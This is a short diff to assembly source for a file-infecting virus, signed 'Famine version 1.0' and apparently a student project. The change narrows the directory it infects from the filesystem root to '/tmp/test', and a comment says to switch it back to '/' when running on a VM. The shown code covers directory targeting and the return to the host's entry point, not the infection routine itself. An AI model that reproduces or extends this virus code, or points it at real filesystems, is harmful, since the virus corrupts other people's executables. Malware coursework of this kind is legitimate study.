@@ -24,7 +24,7 @@ _start:
 	mov  rbp, rsp
 	sub  rsp, STRUCT_SIZE
 
-	lea rbx, [rel rootdir1]
+	lea rbx, [rel rootdir]
 	.pre_process_dir:
 		mov rdi, rbx
 		call ft_strlen
@@ -45,12 +45,6 @@ _start:
 		sub rsp, RESV_stack
 		call process_root
 		add rsp, RESV_stack
-
-		lea rax, [rel rootdir2]
-		cmp rbx, rax
-		je .exit
-		mov rbx, rax
-		jmp .pre_process_dir
 
 	.exit:
     	cmp qword [rel original_entry], 0
@@ -509,8 +503,7 @@ ft_strlen:
 cdir:				db ".", 0x0
 pdir:				db "..", 0x0
 nl:					db 0xa
-rootdir1:			db "/", 0x0
-rootdir2:			db "/tmp/test2/", 0x0
+rootdir:			db "/tmp/test", 0x0	; if the virus is running on a vm change it to "/", otherwise keep testing on "/tmp/test"
 signature:			db "Famine version 1.0 (c)oded by Yuuta - beddinao"
 sig_len:   			equ $ - signature
 virus_vaddr:		dq 0		; always keep at the end of this file
